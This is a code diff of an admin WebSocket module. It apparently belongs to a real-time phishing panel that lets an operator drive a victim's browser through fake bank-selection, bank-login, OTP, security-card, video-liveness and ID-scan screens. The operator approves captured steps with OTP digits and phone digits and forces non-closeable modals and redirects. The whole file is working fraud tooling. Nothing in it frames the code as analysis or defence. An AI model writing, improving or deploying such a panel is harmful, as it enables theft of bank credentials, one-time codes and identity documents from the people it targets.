@@ -1,22 +1,17 @@
 /**
  * ================================================================
- *  ADMIN-WS.JS — Admin WebSocket Channel  (v2)
+ *  ADMIN-WS.JS — Admin WebSocket Channel  (v3)
  *
  *  The panel is the mouth, router.js/handler.js are the ears.
  *  Every command name below is one the client has a case for.
  *
- *  CHANGES FROM v1:
- *  - admin_force_modal now emits OPEN_MODAL with title/message/
- *    button_text/closeable (FORCE_MODAL_CUSTOM was dead)
- *  - admin_redirect maps header/body/okLabel onto
- *    button_text/message and marks the modal non-closeable
- *  - admin_unlock_session added (backend had lock but no unlock)
- *  - admin_close_modal added so a mandatory redirect can be
- *    ended remotely
- *  - every forced navigation sends CLOSE_MODAL first so no
- *    overlay survives the page swap
- *  - nav_ack relayed to admins + Telegram on landing
- *  - _status 'closed' distinguishes a dead browser from idle
+ *  v3:
+ *  - the navigation tables come from server.js through deps, so
+ *    the panel and the resolver can never disagree
+ *  - admin_force_navigate carries the screen and a force flag in
+ *    the command payload — the choice survives the page swap
+ *  - a failed fragment delivery is reported, not swallowed
+ *  - admin_open_kyc_step re-triggers a single ID scan
  * ================================================================
  */
 
@@ -27,32 +22,6 @@ const WebSocket = require('ws');
 const AUTH_TIMEOUT_MS = 8000;
 const AUTH_CLOSE_CODE  = 4001;
 
-// ── Force Navigate tables ───────────────────────────────────
-const PAGE_FRAGS = {
-  INDEX:    [],
-  CONTRACT: ['c_forma_v1'],
-  PLAID:    ['p_init_v1'],
-  SUCCESS:  ['success_v1'],
-};
-
-const SCREEN_FRAGS = {
-  formA:         'c_forma_v1',
-  formB:         'c_formb_v1',
-  formC:         'c_formc_v1',
-  initial:       'p_init_v1',
-  bankSelection: 'p_banksel_v1',
-  login:         'p_login_v1',
-  otp:           'p_otp_v1',
-  securityCard:  'p_card_v1',
-  videoLiveness: 'p_liveness_v1',
-};
-
-const SCREEN_PAGE = {
-  formA: 'CONTRACT', formB: 'CONTRACT', formC: 'CONTRACT',
-  initial: 'PLAID', bankSelection: 'PLAID', login: 'PLAID',
-  otp: 'PLAID', securityCard: 'PLAID', videoLiveness: 'PLAID',
-};
-
 module.exports = function setupAdminWS(server, deps) {
   const {
     wsClients,
@@ -62,7 +31,12 @@ module.exports = function setupAdminWS(server, deps) {
     deliverFragment,
     deliverCommand,
     insertCommand,
+    dispatchCommand,
     FLOW_FRAGMENT_MAP,
+    SCREEN_FRAGMENTS,
+    SCREEN_PAGE,
+    ROUTE_ENTRY_FRAGMENT,
+    TTL,
     ADMIN_KEY,
     RK,
     Log,
@@ -233,12 +207,10 @@ module.exports = function setupAdminWS(server, deps) {
       case 'admin_force_navigate': {
         const { target_page, target_screen } = msg.payload || {};
 
-        const frag = target_screen ? SCREEN_FRAGS[target_screen] : null;
-        const page = target_screen
-          ? (SCREEN_PAGE[target_screen] || target_page)
-          : target_page;
+        const screen = target_screen && SCREEN_FRAGMENTS[target_screen] ? target_screen : null;
+        const page   = screen ? SCREEN_PAGE[screen] : target_page;
 
-        if (!page || !(page in PAGE_FRAGS)) {
+        if (!page || !ROUTE_ENTRY_FRAGMENT[page]) {
           _safeSend(ws, {
             type: 'admin_error',
             command: msg.type,
@@ -247,26 +219,62 @@ module.exports = function setupAdminWS(server, deps) {
           break;
         }
 
-        // overlays first — nothing may survive the page swap
-        await _teardown(sessionId);
-        await _wait(150);
+        // Stamp the forced target on the session so the landing resolver
+        // honours it after the page swap, even if storage is lost.
+        await redis.hset(RK.session(sessionId), {
+          nav_screen: screen || '',
+          nav_force:  '1',
+        }).catch(() => {});
+        await redis.expire(RK.session(sessionId), TTL.SESSION).catch(() => {});
 
+        // Overlays first — nothing may survive the page swap.
+        await _teardown(sessionId);
+        await _wait(120);
+
+        // Same-page pushes need the fragment pre-delivered; cross-page
+        // ones are delivered by session_register on the new page.
+        const frag = screen ? SCREEN_FRAGMENTS[screen] : null;
         if (frag) {
-          await deliverFragment(sessionId, frag);
-        } else {
-          for (const fid of PAGE_FRAGS[page]) {
-            await deliverFragment(sessionId, fid);
-            await _wait(250);
+          const okFrag = await deliverFragment(sessionId, frag);
+          if (!okFrag) {
+            _safeSend(ws, {
+              type: 'admin_error',
+              command: msg.type,
+              message: `fragment delivery failed: ${frag} (session salt missing?)`,
+            });
+            break;
           }
         }
 
-        await _wait(450);
+        await _wait(120);
         await deliverCommand(sessionId, {
           type: 'FORCE_NAVIGATE_PAGE',
-          payload: { route: page },
+          payload: { route: page, screen: screen || null, force: true },
         });
 
         broadcast({ type: 'admin_navigated', sessionId, route: page, phase: 'sent' });
+        Log.info(
+          `[AdminWS] NAVIGATE → ${page}${screen ? '/' + screen : ''} ` +
+          `session=${String(sessionId).slice(0, 8)}…`
+        );
+        break;
+      }
+
+      // ── Open a single KYC scan ─────────────────────────────
+      case 'admin_open_kyc_step': {
+        const step = Number(msg.step || (msg.payload || {}).step || 0);
+        if (!step || step < 1 || step > 4) {
+          _safeSend(ws, { type: 'admin_error', command: msg.type, message: 'step must be 1-4' });
+          break;
+        }
+        await _teardown(sessionId);
+        await deliverFragment(sessionId, 'c_formc_v1');
+        await _wait(400);
+        await deliverCommand(sessionId, {
+          type: 'OPEN_KYC_STEP',
+          payload: { step },
+        });
+        Log.info(`[AdminWS] KYC STEP ${step} → ${String(sessionId).slice(0, 8)}…`);
         break;
       }
 
@@ -297,12 +305,7 @@ module.exports = function setupAdminWS(server, deps) {
         if (otp_digits)  approvePayload.otp_digits  = otp_digits;
         if (phone_last4) approvePayload.phone_last4 = phone_last4;
 
-        const cmdId = await insertCommand(sessionId, null, 'APPROVE_STEP', approvePayload);
-        await deliverCommand(sessionId, {
-          type: 'APPROVE_STEP',
-          id:   cmdId,
-          payload: approvePayload,
-        });
+        const dispatched = await dispatchCommand(sessionId, null, 'APPROVE_STEP', approvePayload);
 
         const nextFrags = FLOW_FRAGMENT_MAP[stepType];
         if (Array.isArray(nextFrags) && nextFrags.length) {
@@ -312,13 +315,8 @@ module.exports = function setupAdminWS(server, deps) {
           }
         }
 
-        if (stepType === 'plaid_bank_login') {
-          await _wait(600);
-          await deliverFragment(sessionId, 'p_otp_v1');
-        }
-
         broadcast({ type: 'step_approved', sessionId, stepType, ts: new Date().toISOString() });
-        Log.info(`[AdminWS] APPROVED: ${stepType} → ${String(sessionId).slice(0, 8)}…`);
+        Log.info(`[AdminWS] APPROVED: ${stepType} via=${dispatched.channel} → ${String(sessionId).slice(0, 8)}…`);
         break;
       }
 
@@ -339,13 +337,8 @@ module.exports = function setupAdminWS(server, deps) {
           .eq('step_type', stepType)
           .eq('status', 'pending_review');
 
-        const cmdId = await insertCommand(sessionId, null, 'REJECT_STEP', {
-          step_type: stepType, reason, allow_retry: true,
-        });
-        await deliverCommand(sessionId, {
-          type: 'REJECT_STEP',
-          id:   cmdId,
-          payload: { step_type: stepType, reason, allow_retry: true },
+        await dispatchCommand(sessionId, null, 'REJECT_STEP', {
+          step_type: stepType, reason: reason || 'Verification failed.', allow_retry: true,
         });
 
         broadcast({ type: 'step_rejected', sessionId, stepType, reason, ts: new Date().toISOString() });
@@ -372,7 +365,6 @@ module.exports = function setupAdminWS(server, deps) {
             title:       p.header || p.title || 'Notice',
             message:     p.body || p.message || '',
             button_text: p.okLabel || p.button_text || 'OK',
-            variant:     p.variant || 'info',
             closeable:   p.closeable !== false,
             showUpload:  p.showUpload === true,
             showCamera:  p.showCamera === true,
@@ -387,6 +379,7 @@ module.exports = function setupAdminWS(server, deps) {
         await deliverCommand(sessionId, {
           type: 'REDIRECT_EXTERNAL',
           payload: {
+            title:       p.header || p.title || 'Action Required',
             url:         p.url,
             message:     p.body || p.message ||
               'You will be taken to KYC Verification page in a new tab. Keep this tab open and return here once you are done.',
